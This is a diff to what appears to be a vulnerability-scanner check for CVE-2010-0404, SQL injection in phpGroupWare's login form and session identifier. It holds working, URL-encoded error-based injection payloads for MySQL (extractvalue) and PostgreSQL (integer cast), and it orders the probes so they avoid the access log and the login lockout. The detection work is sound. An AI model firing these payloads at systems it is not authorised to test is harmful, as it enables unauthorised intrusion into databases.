@@ -26,19 +26,26 @@
 #
 # Detection, per install directory ("", /phpgroupware, /phpgw):
 #   1. GET <dir>/login.php: a phpGroupWare login form (login + passwd fields,
-#      passwd_type or a phpGroupWare marker), version from "phpGroupWare <v>".
-#   2. Proof (QoD 97): a login whose user name is
-#        <rand>' AND extractvalue(1,concat(0x7e,A*B)) AND '1'='1        (MySQL)
-#        <rand>' AND 1=CAST(CHR(126)||CAST(C*D AS TEXT) AS INTEGER) AND '1'='1
+#      passwd_type or a phpGroupWare marker), version from "phpGroupWare <v>"
+#      or, on templates printing it bare, a lone "0.9.x.yyy".
+#   2. Proof (QoD 97), cheapest and quietest first:
+#      a. GET <dir>/index.php with the session identifier set to
+#           <rand>' AND extractvalue(1,concat(0x7e,A*B)) AND '1'='1        (MySQL)
+#           <rand>' AND 1=CAST(CHR(126)||CAST(C*D AS TEXT) AS INTEGER) AND '1'='1
 #                                                                  (PostgreSQL)
-#      with random operands; the database error carrying the product
-#      ("XPATH syntax error: '~<A*B>'" / invalid input syntax for integer:
-#      "~<C*D>") can only come from the database evaluating the injection. The
-#      user names are always false and the query fails, so no session is opened
-#      and nothing is written. Then the same two payloads as the sessionid of
-#      GET <dir>/index.php (installs with LDAP/other authentication but db
-#      sessions; a SELECT, nothing written).
-#   3. Proof (QoD 75, MySQL 5.0 without extractvalue): user name <rand>' gives
+#         (db sessions; a SELECT, nothing logged or written);
+#      b. one login with the MySQL user name;
+#      c. only when that login broke the phpgw_accounts query (halt page), one
+#         login with the PostgreSQL user name.
+#      The database error carrying the product ("XPATH syntax error:
+#      '~<A*B>'" / invalid input syntax for integer: "~<C*D>") can only come
+#      from the database evaluating the injection. An injected query fails
+#      and halt() ends the request before the login is logged.
+#      Every failed login on a non-injectable install is logged in
+#      phpgw_access_log and counts towards the per-IP lockout (3 within 30
+#      minutes by default), so such a target gets exactly one failed login.
+#   3. Proof (QoD 75, MySQL 5.0 without extractvalue — the MySQL login broke
+#      the query but carried no product): user name <rand>' gives
 #      the login query's "Invalid SQL" halt quoting <rand>'' with a database
 #      error, while the control user name <rand> gives no database error.
 #   4. Fallback (QoD 70): nothing proven in any directory (magic_quotes_gpc on,
@@ -66,18 +73,22 @@ description: |
   releases also let a logged-in user include local files through the app
   parameter of about.php. In the web root and in the /phpgroupware and /phpgw
   directories, the feed first checks that login.php shows the phpGroupWare
-  login form. It then submits logins whose user name closes the quoted string
+  login form. It then sends values that close the quoted string
   and adds an expression the database must evaluate: a MySQL extractvalue()
   call and a PostgreSQL integer cast, each built from two random numbers. The
   installation is reported when the page shows the database error carrying
-  their product, which only the database can compute. The same two values are
-  then tried as the session identifier of index.php, which covers
-  installations that authenticate users elsewhere but keep sessions in the
-  database. On MySQL versions without extractvalue(), a user name ending in a
-  single quote must produce the login query's database error page while the
-  same name without the quote does not. The test user names are always false
-  and every injected query fails, so no session is opened and nothing is
-  written. When nothing can be proven (for example with magic_quotes_gpc
+  their product, which only the database can compute. These values are first
+  sent as the session identifier of index.php, which covers installations that
+  keep sessions in the database, then as the user name of one login, and the
+  PostgreSQL user name is only sent when that login broke the query. On MySQL
+  versions without extractvalue(), a user name ending in a single quote must
+  produce the login query's database error page while the same name without
+  the quote does not. The test user names are always false and an injected
+  query fails before anything is recorded, so no session is opened. On an
+  installation that is not injectable, the feed sends a single login, which
+  phpGroupWare records as an ordinary failed login in its access log (it locks
+  an address out after three within 30 minutes by default). When nothing can
+  be proven (for example with magic_quotes_gpc
   enabled), the feed reports the version shown on the login page when it is
   before 0.9.16.016.
 cves: [CVE-2010-0404]
@@ -157,6 +168,11 @@ steps:
     var_name: ctl
     var_value: {status: 0, body: ""}
 
+  - id: init-halt
+    action: set_var
+    var_name: lh
+    var_value: false
+
   - id: init-proof
     action: set_var
     var_name: v97
@@ -182,6 +198,10 @@ steps:
           && (ereg("name=['\"]?passwd_type['\" >]", b, true) || ereg("phpGroupWare", b, true)) {
         out.found = true;
         let m = eregmatch("phpGroupWare\\s+([0-9]+\\.[0-9]+\\.[0-9]+(\\.[0-9]+)?)", b, true);
+        if m.len() < 2 {
+          // templates that print the bare version (idsociety, justweb, verdilak)
+          m = eregmatch(">\\s*(0\\.9\\.[0-9]+\\.[0-9]{3})\\s*<", b);
+        }
         if m.len() >= 2 {
           out.version = m[1];
           let n = split(m[1], ".");
@@ -194,54 +214,11 @@ steps:
       }
       out
 
-  # Proof 1: login user name, MySQL extractvalue() with a computed constant.
-  - id: login-mysql
-    action: http_request
-    condition: "fp.found == true"
-    method: POST
-    path: "{{dir}}/login.php"
-    port: "{{port}}"
-    tls_insecure: true
-    follow_redirects: false
-    timeout_secs: 10
-    headers:
-      Content-Type: "application/x-www-form-urlencoded"
-    body: "passwd_type=text&login={{rv.u}}%27+AND+extractvalue%281%2Cconcat%280x7e%2C{{rv.a}}*{{rv.b}}%29%29+AND+%271%27%3D%271&passwd={{rv.p}}&submitit=Login"
-    store_as: lmy
-
-  # Proof 2: login user name, PostgreSQL integer cast of a computed text.
-  - id: login-pgsql
-    action: http_request
-    condition: "fp.found == true"
-    method: POST
-    path: "{{dir}}/login.php"
-    port: "{{port}}"
-    tls_insecure: true
-    follow_redirects: false
-    timeout_secs: 10
-    headers:
-      Content-Type: "application/x-www-form-urlencoded"
-    body: "passwd_type=text&login={{rv.u}}%27+AND+1%3DCAST%28CHR%28126%29%7C%7CCAST%28{{rv.c}}*{{rv.d}}+AS+TEXT%29+AS+INTEGER%29+AND+%271%27%3D%271&passwd={{rv.p}}&submitit=Login"
-    store_as: lpg
-
-  - id: judge-login
-    action: script
-    store_as: v97
-    code: |
-      let my = if type_of(lmy.body) == "string" { lmy.body } else { "" };
-      let pg = if type_of(lpg.body) == "string" { lpg.body } else { "" };
-      if fp.found && ereg("XPATH syntax error: ?('|&#0?39;|&#x27;|&apos;)?~" + rv.prod + "\\b", my, true) {
-        "proof: POST " + dir + "/login.php (phpGroupWare " + fp.version + ") with user name " + rv.u + "' AND extractvalue(1,concat(0x7e," + rv.a + "*" + rv.b + ")) AND '1'='1 returned the MySQL error XPATH syntax error: '~" + rv.prod + "' — the database computed " + rv.a + "*" + rv.b + " from the injected login user name"
-      } else if fp.found && ereg("invalid input syntax for (type )?integer: ?(\"|&quot;|&#0?34;)?~" + rv.prodpg + "\\b", pg, true) {
-        "proof: POST " + dir + "/login.php (phpGroupWare " + fp.version + ") with user name " + rv.u + "' AND 1=CAST(CHR(126)||CAST(" + rv.c + "*" + rv.d + " AS TEXT) AS INTEGER) AND '1'='1 returned the PostgreSQL error invalid input syntax for (type) integer: \"~" + rv.prodpg + "\" — the database computed " + rv.c + "*" + rv.d + " from the injected login user name"
-      } else {
-        ""
-      }
-
-  # Proof 3: the same expressions as the session identifier (db sessions).
+  # Proof 1: the session identifier (db sessions). A GET, so no failed login
+  # is logged; tried first.
   - id: session-mysql
     action: http_request
-    condition: "fp.found == true && v97 == \"\""
+    condition: "fp.found == true"
     method: GET
     path: "{{dir}}/index.php?sessionid={{rv.u}}%27+AND+extractvalue%281%2Cconcat%280x7e%2C{{rv.a}}*{{rv.b}}%29%29+AND+%271%27%3D%271&kp3={{rv.k}}"
     port: "{{port}}"
@@ -252,7 +229,7 @@ steps:
 
   - id: session-pgsql
     action: http_request
-    condition: "fp.found == true && v97 == \"\""
+    condition: "fp.found == true"
     method: GET
     path: "{{dir}}/index.php?sessionid={{rv.u}}%27+AND+1%3DCAST%28CHR%28126%29%7C%7CCAST%28{{rv.c}}*{{rv.d}}+AS+TEXT%29+AS+INTEGER%29+AND+%271%27%3D%271&kp3={{rv.k}}"
     port: "{{port}}"
@@ -267,12 +244,79 @@ steps:
     code: |
       let my = if type_of(smy.body) == "string" { smy.body } else { "" };
       let pg = if type_of(spg.body) == "string" { spg.body } else { "" };
-      if v97 != "" {
-        v97
-      } else if fp.found && ereg("XPATH syntax error: ?('|&#0?39;|&#x27;|&apos;)?~" + rv.prod + "\\b", my, true) {
+      if fp.found && ereg("XPATH syntax error: ?('|&#0?39;|&#x27;|&apos;)?~" + rv.prod + "\\b", my, true) {
         "proof: GET " + dir + "/index.php (phpGroupWare " + fp.version + ") with sessionid " + rv.u + "' AND extractvalue(1,concat(0x7e," + rv.a + "*" + rv.b + ")) AND '1'='1 returned the MySQL error XPATH syntax error: '~" + rv.prod + "' — the database computed " + rv.a + "*" + rv.b + " from the injected session identifier"
       } else if fp.found && ereg("invalid input syntax for (type )?integer: ?(\"|&quot;|&#0?34;)?~" + rv.prodpg + "\\b", pg, true) {
         "proof: GET " + dir + "/index.php (phpGroupWare " + fp.version + ") with sessionid " + rv.u + "' AND 1=CAST(CHR(126)||CAST(" + rv.c + "*" + rv.d + " AS TEXT) AS INTEGER) AND '1'='1 returned the PostgreSQL error invalid input syntax for (type) integer: \"~" + rv.prodpg + "\" — the database computed " + rv.c + "*" + rv.d + " from the injected session identifier"
+      } else {
+        ""
+      }
+
+  # Proof 2: login user name, MySQL extractvalue() with a computed constant.
+  - id: login-mysql
+    action: http_request
+    condition: "fp.found == true && v97 == \"\""
+    method: POST
+    path: "{{dir}}/login.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "passwd_type=text&login={{rv.u}}%27+AND+extractvalue%281%2Cconcat%280x7e%2C{{rv.a}}*{{rv.b}}%29%29+AND+%271%27%3D%271&passwd={{rv.p}}&submitit=Login"
+    store_as: lmy
+
+  - id: judge-login-mysql
+    action: script
+    store_as: v97
+    code: |
+      let my = if type_of(lmy.body) == "string" { lmy.body } else { "" };
+      if v97 != "" {
+        v97
+      } else if fp.found && ereg("XPATH syntax error: ?('|&#0?39;|&#x27;|&apos;)?~" + rv.prod + "\\b", my, true) {
+        "proof: POST " + dir + "/login.php (phpGroupWare " + fp.version + ") with user name " + rv.u + "' AND extractvalue(1,concat(0x7e," + rv.a + "*" + rv.b + ")) AND '1'='1 returned the MySQL error XPATH syntax error: '~" + rv.prod + "' — the database computed " + rv.a + "*" + rv.b + " from the injected login user name"
+      } else {
+        ""
+      }
+
+  # Did the MySQL payload break the login query itself (db::halt() quoting the
+  # phpgw_accounts lookup)? Only then are further logins sent: on an install
+  # that escapes the value, each probe is an ordinary failed login that
+  # phpGroupWare logs and counts towards its per-IP lockout (3 by default), so
+  # a non-injectable target only ever sees this one.
+  - id: judge-halt
+    action: script
+    store_as: lh
+    code: |
+      let my = if type_of(lmy.body) == "string" { lmy.body } else { "" };
+      fp.found && ereg("Invalid SQL:\\s*SELECT \\* FROM phpgw_accounts WHERE account_lid", my, true)
+        && ereg("(MySQL|PostgreSQL) Error", my, true)
+
+  # Proof 3: login user name, PostgreSQL integer cast of a computed text.
+  - id: login-pgsql
+    action: http_request
+    condition: "fp.found == true && v97 == \"\" && lh == true"
+    method: POST
+    path: "{{dir}}/login.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "passwd_type=text&login={{rv.u}}%27+AND+1%3DCAST%28CHR%28126%29%7C%7CCAST%28{{rv.c}}*{{rv.d}}+AS+TEXT%29+AS+INTEGER%29+AND+%271%27%3D%271&passwd={{rv.p}}&submitit=Login"
+    store_as: lpg
+
+  - id: judge-login-pgsql
+    action: script
+    store_as: v97
+    code: |
+      let pg = if type_of(lpg.body) == "string" { lpg.body } else { "" };
+      if v97 != "" {
+        v97
+      } else if fp.found && ereg("invalid input syntax for (type )?integer: ?(\"|&quot;|&#0?34;)?~" + rv.prodpg + "\\b", pg, true) {
+        "proof: POST " + dir + "/login.php (phpGroupWare " + fp.version + ") with user name " + rv.u + "' AND 1=CAST(CHR(126)||CAST(" + rv.c + "*" + rv.d + " AS TEXT) AS INTEGER) AND '1'='1 returned the PostgreSQL error invalid input syntax for (type) integer: \"~" + rv.prodpg + "\" — the database computed " + rv.c + "*" + rv.d + " from the injected login user name"
       } else {
         ""
       }
@@ -291,11 +335,12 @@ steps:
         remediation: "Upgrade phpGroupWare to 0.9.16.016 or later."
       stop: true
 
-  # Proof 4 (MySQL without extractvalue): a lone quote must break the login
-  # query, while the same user name without it must not.
+  # Proof 4 (MySQL without extractvalue, the login query already broke): a
+  # lone quote must break the login query, while the same user name without
+  # it must not.
   - id: login-quote
     action: http_request
-    condition: "fp.found == true && v97 == \"\""
+    condition: "fp.found == true && v97 == \"\" && lh == true"
     method: POST
     path: "{{dir}}/login.php"
     port: "{{port}}"
@@ -309,7 +354,7 @@ steps:
 
   - id: login-control
     action: http_request
-    condition: "fp.found == true && v97 == \"\" && qt.status != 0"
+    condition: "fp.found == true && v97 == \"\" && lh == true && qt.status != 0"
     method: POST
     path: "{{dir}}/login.php"
     port: "{{port}}"
